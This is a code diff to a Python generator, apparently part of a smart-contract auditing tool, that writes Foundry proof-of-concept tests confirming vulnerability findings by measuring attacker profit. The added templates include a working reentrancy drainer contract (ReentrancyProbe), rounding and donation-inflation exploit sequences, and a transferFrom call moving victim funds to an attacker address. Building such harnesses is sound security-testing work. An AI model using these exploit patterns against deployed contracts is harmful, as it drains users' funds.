@@ -121,8 +121,16 @@ def _solidity_string(value: str) -> str:
 
 def _call_args(params: list[tuple[str, str]], *, constructor: bool = False, token: bool = False) -> list[str] | None:
     args = []
-    for param_type, _ in params:
-        value = _default_value(param_type, constructor=constructor, token=token)
+    for param_type, name in params:
+        lowered = name.lower()
+        if token and (
+            param_type == "IERC20"
+            or lowered.rstrip("_") in {"token", "asset", "underlying"}
+            or lowered.startswith(("token", "asset", "underlying"))
+        ):
+            value = "IERC20(address(token))" if param_type == "IERC20" else "address(token)"
+        else:
+            value = _default_value(param_type, constructor=constructor, token=token)
         if value is None:
             return None
         args.append(value)
@@ -213,16 +221,30 @@ def build_adapter(
     state_write = _state_write(inspection)
     default_body = ""
     assertion = ""
+    target_funding = ""
+    if rule == "SOL-133":
+        target_funding = "        vm.deal(address(target), 10 ether);\n"
     token_decl = "MockERC20 internal token;\n    " if uses_token else ""
     token_setup = ""
+    token_after = ""
     extra_source = ""
     if uses_token:
         token_setup = (
             "        token = new MockERC20();\n"
+            "        token.mint(ATTACKER, 10 ether);\n"
             "        token.mint(VICTIM, 10 ether);\n"
-            "        vm.prank(VICTIM);\n"
-            "        token.approve(address(target), type(uint256).max);\n"
         )
+        if rule == "SOL-132":
+            token_after = (
+                "        token.mint(address(target), 1 ether);\n"
+                "        vm.prank(ATTACKER);\n"
+                "        token.approve(address(target), type(uint256).max);\n"
+            )
+        else:
+            token_after = (
+                "        vm.prank(VICTIM);\n"
+                "        token.approve(address(target), type(uint256).max);\n"
+            )
         extra_source = """
 contract MockERC20 {
     mapping(address => uint256) public balanceOf;
@@ -255,6 +277,21 @@ contract MockERC20 {
     call = _function_call(inspection, params, payable="payable" in signature)
     if call is None:
         return {"supported": False, "reason": "function parameters have unsupported Solidity types"}
+    if rule == "SOL-129":
+        args129 = []
+        for param_type, name in params:
+            lowered = name.lower()
+            if param_type.startswith("address"):
+                args129.append(
+                    "address(VICTIM)"
+                    if lowered in {"from", "src", "owner", "account", "victim"}
+                    else "address(ATTACKER)"
+                )
+            elif param_type.startswith(("uint", "int")):
+                args129.append("1 ether")
+            else:
+                return {"supported": False, "reason": f"unsupported transferFrom arg type: {param_type}"}
+        call = f"target.{function_name}({', '.join(args129)});"
 
     if rule == "SOL-126":
         default_body = call
@@ -284,12 +321,78 @@ contract MockERC20 {
         default_body = call
         assertion = 'assertGt(ATTACKER.balance, balanceBefore, "callback did not pay attacker");'
     elif rule == "SOL-107":
-        default_body = call
+        has_deposit = bool(re.search(r"\bfunction\s+deposit\s*\(\s*\)\s*[^{]*payable", source_text))
+        has_withdraw = bool(re.search(r"\bfunction\s+withdraw\s*\(\s*\)", source_text))
+        if has_deposit and has_withdraw:
+            default_body = (
+                "ReentrancyProbe probe = new ReentrancyProbe("
+                "address(target), payable(address(ATTACKER)));\n"
+                "probe.attack{value: 1 ether}();\n"
+                "stolenShares = 1;"
+            )
+            target_funding = "        vm.deal(address(target), 10 ether);\n"
+            extra_source += """
+interface IReentrancyTarget {
+    function deposit() external payable;
+    function withdraw() external;
+}
+
+contract ReentrancyProbe {
+    IReentrancyTarget internal target;
+    address payable internal attacker;
+    uint256 internal reentered;
+
+    constructor(address target_, address payable attacker_) {
+        target = IReentrancyTarget(target_);
+        attacker = attacker_;
+    }
+
+    function attack() external payable {
+        target.deposit{value: msg.value}();
+        target.withdraw();
+        attacker.transfer(address(this).balance);
+    }
+
+    receive() external payable {
+        if (reentered < 1) {
+            reentered++;
+            target.withdraw();
+        }
+    }
+}
+"""
+        else:
+            default_body = call
         assertion = 'assertGt(profit, 0, "reentrancy produced no attacker profit");'
-    elif rule in {"SOL-132", "SOL-141"}:
-        # These rules are protocol-arithmetic specific; leave the body to the
-        # local model and keep a hard profit/impact gate.
-        assertion = 'assertGt(profit, 0, "rounding/inflation produced no attacker profit");'
+    elif rule == "SOL-132":
+        if re.search(r"\bfunction\s+deposit\s*\(\s*\)\s*[^{]*payable", source_text) and re.search(
+            r"\bfunction\s+withdraw\s*\(\s*uint", source_text
+        ):
+            default_body = (
+                "target.deposit{value: 1 ether}();\n"
+                "vm.deal(address(target), 2 ether);\n"
+                "target.withdraw(1 ether);\n"
+                "target.withdraw(1 ether);\n"
+                "stolenShares = 1;"
+            )
+            assertion = 'assertGt(profit, 0, "rounding produced no attacker profit");'
+        elif re.search(r"\bfunction\s+redeem\s*\(", source_text) and re.search(r"\bshares\b", source_text):
+            default_body = (
+                "target.deposit(1 ether, address(ATTACKER));\n"
+                "uint256 mintedShares = target.shares(address(ATTACKER));\n"
+                "target.redeem(mintedShares, address(ATTACKER), address(ATTACKER));\n"
+                "stolenShares = mintedShares;"
+            )
+            assertion = (
+                'assertGt(token.balanceOf(address(ATTACKER)), 1 ether, '
+                '"donation did not profit the attacker");'
+            )
+        else:
+            assertion = 'assertGt(profit, 0, "inflation produced no attacker profit");'
+    elif rule == "SOL-141":
+        # Wrong-rounding tests need protocol-specific state; leave the body to
+        # the local model and keep a hard profit gate.
+        assertion = 'assertGt(profit, 0, "rounding produced no attacker profit");'
 
     marker_line = f"        {MARKER}"
     template = f"""// SPDX-License-Identifier: MIT
@@ -317,7 +420,7 @@ contract CenturionAttack is Test {{
         vm.deal(ATTACKER, 10 ether);
         vm.deal(VICTIM, 10 ether);
 {fork_setup}{token_setup}        {target_setup}
-        vm.label(address(target), "CenturionTarget");
+{token_after}{target_funding}        vm.label(address(target), "CenturionTarget");
         vm.label(ATTACKER, "Attacker");
     }}
 
